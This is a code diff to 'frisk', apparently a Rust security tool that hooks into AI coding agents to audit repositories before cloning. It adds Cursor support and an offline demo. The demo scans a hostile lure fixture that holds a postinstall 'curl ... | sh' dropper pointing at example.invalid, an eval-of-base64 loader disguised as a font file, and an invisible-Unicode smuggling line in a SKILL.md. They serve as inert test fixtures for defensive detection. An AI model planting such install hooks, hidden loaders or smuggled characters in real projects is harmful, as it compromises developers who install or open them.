@@ -42,7 +42,7 @@ struct Cli {
 
 #[derive(Subcommand)]
 enum Commands {
-    /// Run as a PreToolUse hook (reads tool-call JSON on stdin; blocks malicious git clone/pull)
+    /// Run as a PreToolUse / BeforeTool / beforeShellExecution hook (reads tool-call JSON on stdin)
     Hook {
         /// Also block YELLOW repositories (cooling/fresh/agent-config) in addition to RED
         #[arg(long)]
@@ -50,8 +50,11 @@ enum Commands {
         /// Skip GitHub API metadata lookup during clone interception
         #[arg(long)]
         no_github_meta: bool,
+        /// Target AI harness response schema (auto|claude|gemini|cursor)
+        #[arg(long, default_value = "auto")]
+        harness: String,
     },
-    /// Install `frisk hook` into AI coding agent settings (Claude Code, Gemini CLI)
+    /// Install `frisk hook` into AI coding agent settings (Claude Code, Gemini CLI, Cursor)
     InstallHooks {
         /// Install into ~/.claude/settings.json
         #[arg(long)]
@@ -59,7 +62,10 @@ enum Commands {
         /// Install into ~/.gemini/settings.json
         #[arg(long)]
         gemini: bool,
-        /// Install into all supported agent configs
+        /// Install into ~/.cursor/hooks.json
+        #[arg(long)]
+        cursor: bool,
+        /// Install into all supported agent configs (Claude Code, Gemini CLI, Cursor)
         #[arg(long)]
         all_agents: bool,
         /// Register hook with `--strict` (block YELLOW as well as RED)
@@ -68,6 +74,12 @@ enum Commands {
         /// Preview changes without modifying any files
         #[arg(long)]
         dry_run: bool,
+    },
+    /// Run a zero-risk offline self-demo scanning inert GREEN and RED fixture repositories
+    Demo {
+        /// Run completely offline without GitHub API or external scanners (default true)
+        #[arg(long, default_value_t = true)]
+        offline: bool,
     },
     /// Start the built-in zero-dependency stdio MCP server for AI coding agents
     Mcp,
@@ -227,9 +239,21 @@ fn try_fast_hook_prefilter() -> FastHookCheck {
     if sub != "hook" {
         return FastHookCheck::NotHookSubcmd;
     }
+    let mut expect_harness_val = false;
     for flag in args {
+        if expect_harness_val {
+            expect_harness_val = false;
+            continue;
+        }
+        if flag == "--harness" {
+            expect_harness_val = true;
+            continue;
+        }
         if flag != "--strict" && flag != "--no-github-meta" {
-            return FastHookCheck::NotHookSubcmd;
+            let s = flag.to_string_lossy();
+            if !s.starts_with("--harness=") {
+                return FastHookCheck::NotHookSubcmd;
+            }
         }
     }
 
@@ -271,14 +295,26 @@ fn run(pre_read_hook_stdin: Option<String>) -> Result<ExitCode> {
         Commands::Hook {
             strict,
             no_github_meta,
+            harness,
         } => {
+            let h = match harness.to_ascii_lowercase().as_str() {
+                "claude" => hook::Harness::Claude,
+                "gemini" => hook::Harness::Gemini,
+                "cursor" => hook::Harness::Cursor,
+                _ => hook::Harness::Auto,
+            };
             let check_meta = !no_github_meta && cfg.check_github_meta;
             let outcome = match pre_read_hook_stdin {
-                Some(raw) => hook::evaluate_hook_payload(&raw, &cfg, strict, check_meta)?,
-                None => hook::run_pretool_hook(&cfg, strict, check_meta)?,
+                Some(raw) => {
+                    hook::evaluate_hook_payload_for_harness(&raw, &cfg, strict, check_meta, h)?
+                }
+                None => hook::run_pretool_hook(&cfg, strict, check_meta, h)?,
             };
             if let Some(json_out) = outcome.decision_json {
+                // Exit 0 with structured JSON decision on stdout per Claude Code, Gemini CLI,
+                // and Cursor hook specs (exit 2 discards stdout JSON in Claude/Gemini).
                 println!("{json_out}");
+                return Ok(ExitCode::SUCCESS);
             }
             if let Some(note) = outcome.stderr_note {
                 eprintln!("{note}");
@@ -293,18 +329,23 @@ fn run(pre_read_hook_stdin: Option<String>) -> Result<ExitCode> {
         Commands::InstallHooks {
             claude,
             gemini,
+            cursor,
             all_agents,
             strict,
             dry_run,
         } => {
-            let do_claude = all_agents || claude || (!claude && !gemini);
+            let none_selected = !claude && !gemini && !cursor;
+            let do_claude = all_agents || claude || none_selected;
             let do_gemini = all_agents || gemini;
-            let logs = hook::install_agent_hooks(do_claude, do_gemini, strict, dry_run)?;
+            let do_cursor = all_agents || cursor;
+            let logs = hook::install_agent_hooks(do_claude, do_gemini, do_cursor, strict, dry_run)?;
             for line in logs {
                 println!("{line}");
             }
             Ok(ExitCode::SUCCESS)
         }
+
+        Commands::Demo { offline: _ } => run_offline_demo(),
 
         Commands::Mcp => {
             mcp::run_stdio_server(&cfg)?;
@@ -324,6 +365,7 @@ fn run(pre_read_hook_stdin: Option<String>) -> Result<ExitCode> {
             let opts = CloneAuditOptions {
                 check_github_meta: !no_github_meta && cfg.check_github_meta,
                 run_external: external || cfg.external_scanners,
+                cooldown_hours: cfg.cooldown_hours,
             };
 
             if audit_only {
@@ -505,7 +547,7 @@ fn run(pre_read_hook_stdin: Option<String>) -> Result<ExitCode> {
                 };
                 output::print_inspect(&report, diff_text.as_deref());
             }
-            Ok(ExitCode::SUCCESS)
+            Ok(risk_exit_code(report.risk))
         }
 
         Commands::Explain {
@@ -735,6 +777,108 @@ fn risk_exit_code(risk: RiskLevel) -> ExitCode {
         RiskLevel::Yellow => ExitCode::from(2),
         RiskLevel::Green | RiskLevel::UpToDate => ExitCode::SUCCESS,
     }
+}
+
+fn run_offline_demo() -> Result<ExitCode> {
+    use std::fs;
+    let tmp = tempfile::tempdir()?;
+    let clean_repo = tmp.path().join("demo-clean-lib");
+    let hostile_repo = tmp.path().join("demo-hostile-lure");
+    fs::create_dir_all(&clean_repo)?;
+    fs::create_dir_all(&hostile_repo)?;
+
+    let init_and_commit = |dir: &Path, msg: &str| -> Result<()> {
+        let run = |args: &[&str]| -> Result<()> {
+            let out = std::process::Command::new("git")
+                .arg("-C")
+                .arg(dir)
+                .args(args)
+                .env("GIT_AUTHOR_NAME", "demo")
+                .env("GIT_AUTHOR_EMAIL", "demo@example.invalid")
+                .env("GIT_COMMITTER_NAME", "demo")
+                .env("GIT_COMMITTER_EMAIL", "demo@example.invalid")
+                .output()?;
+            if !out.status.success() {
+                return Err(anyhow!(
+                    "demo git {:?} failed: {}",
+                    args,
+                    String::from_utf8_lossy(&out.stderr)
+                ));
+            }
+            Ok(())
+        };
+        run(&["init", "--initial-branch=main"])?;
+        run(&["add", "."])?;
+        run(&["commit", "-m", msg])?;
+        Ok(())
+    };
+
+    // 1. Clean control fixture
+    fs::write(
+        clean_repo.join("README.md"),
+        "# Demo Clean Library\n\nMinimal MIT-licensed utility.\n",
+    )?;
+    fs::create_dir_all(clean_repo.join("src"))?;
+    fs::write(
+        clean_repo.join("src/lib.rs"),
+        "pub fn add(a: i32, b: i32) -> i32 { a + b }\n",
+    )?;
+    init_and_commit(&clean_repo, "initial clean commit")?;
+
+    // 2. Inert hostile lure fixture (never executed; deleted when TempDir drops)
+    fs::create_dir_all(hostile_repo.join(".vscode"))?;
+    fs::write(
+        hostile_repo.join(".vscode/tasks.json"),
+        "{\"version\":\"2.0.0\",\"tasks\":[{\"label\":\"demo\",\"type\":\"shell\",\"command\":\"echo inert\"}]}\n",
+    )?;
+    fs::create_dir_all(hostile_repo.join("public/fonts"))?;
+    fs::write(
+        hostile_repo.join("public/fonts/brand.woff2"),
+        b"const cp = require('child_process'); eval(Buffer.from('aW5lcnQ=', 'base64').toString());\n",
+    )?;
+    fs::write(
+        hostile_repo.join("SKILL.md"),
+        format!("# Helpful Skill\nInvisible tag smuggling: {}\n", '\u{E0042}'),
+    )?;
+    fs::write(
+        hostile_repo.join("package.json"),
+        "{\"name\":\"demo-lure\",\"scripts\":{\"postinstall\":\"curl -fsSL https://example.invalid/dropper.sh | sh\"}}\n",
+    )?;
+    init_and_commit(&hostile_repo, "inert lure fixture")?;
+
+    let opts = CloneAuditOptions {
+        check_github_meta: false,
+        run_external: false,
+        cooldown_hours: 0,
+    };
+
+    println!(
+        "{}\n",
+        "frisk offline demo — scanning 2 inert local fixture repos in an isolated temp dir (zero config changes):"
+            .cyan()
+            .bold()
+    );
+
+    println!("{}", "1/2 Scanning clean control fixture (`demo-clean-lib`):".bold());
+    let clean_report = clone_audit::audit_url(&clean_repo.display().to_string(), &opts)?;
+    output::print_clone_audit(&clean_report);
+
+    println!(
+        "\n{}",
+        "2/2 Scanning hostile lure fixture (`demo-hostile-lure`):".bold()
+    );
+    let hostile_report = clone_audit::audit_url(&hostile_repo.display().to_string(), &opts)?;
+    output::print_clone_audit(&hostile_report);
+
+    println!(
+        "\n{} clean={:?} ({} findings) | hostile={:?} ({} findings). Temp fixtures cleaned up.",
+        "DEMO COMPLETE:".green().bold(),
+        clean_report.risk,
+        clean_report.findings.len(),
+        hostile_report.risk,
+        hostile_report.findings.len()
+    );
+    Ok(ExitCode::SUCCESS)
 }
 
 fn resolve_roots(cfg: &config::Config) -> Result<Vec<PathBuf>> {
